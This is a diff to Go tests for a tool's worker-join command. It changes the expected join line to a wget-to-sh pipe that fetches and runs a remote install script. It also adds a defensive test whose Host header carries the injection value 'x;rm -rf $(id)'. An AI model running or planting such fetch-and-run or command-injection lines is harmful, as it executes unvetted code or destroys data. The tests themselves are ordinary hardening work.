@@ -559,7 +559,7 @@ func TestClientJoinsWithThePageCommand(t *testing.T) {
 
 	// The page's command names the address; the client joins the server under test, on loopback, with the same words.
 	command := remote.JoinCommand("10.10.2.201:8484")
-	if command != "sudo syp worker install --join 10.10.2.201:8484" {
+	if command != "wget -qO- https://github.com/PeiceOfToast/shrink-your-shit/releases/download/rebuild/install.sh | sh -s -- --worker 10.10.2.201:8484" {
 		t.Fatalf("the page's command = %q", command)
 	}
 	out := &syncBuffer{}
@@ -905,6 +905,30 @@ func TestAJoinStripsControlCharacters(t *testing.T) {
 	}
 	if got := list[0]; got.OS != "linux[2J" || got.Arch != "amd64" || got.Version != "1.0" {
 		t.Errorf("os, arch, version = %q, %q, %q; want the control characters gone", got.OS, got.Arch, got.Version)
+	}
+}
+
+// TestJoinCommandNeverCarriesAHostileHost: with no join base set, the page falls back to the request's Host. A Host
+// that is not a plain host:port must not reach the line the person copies and runs as root.
+func TestJoinCommandNeverCarriesAHostileHost(t *testing.T) {
+	e := newEnv(t, true)
+	cookie := e.setup()
+	e.srv.ready.Load().JoinBase = ""
+	req := httptest.NewRequest(http.MethodGet, "/api/v2/workers/join-command", nil)
+	req.RemoteAddr = lanAddr
+	req.Host = "x;rm -rf $(id)"
+	req.Header.Set("Cookie", cookie.Name+"="+cookie.Value)
+	rec := httptest.NewRecorder()
+	e.srv.ServeHTTP(rec, req)
+	if rec.Code != http.StatusOK {
+		t.Fatalf("join command = %d %s", rec.Code, rec.Body)
+	}
+	var jc joinCommandJSON
+	if err := json.Unmarshal(rec.Body.Bytes(), &jc); err != nil {
+		t.Fatal(err)
+	}
+	if jc.Command != "" {
+		t.Fatalf("a hostile Host got the line %q; want no line", jc.Command)
 	}
 }
 
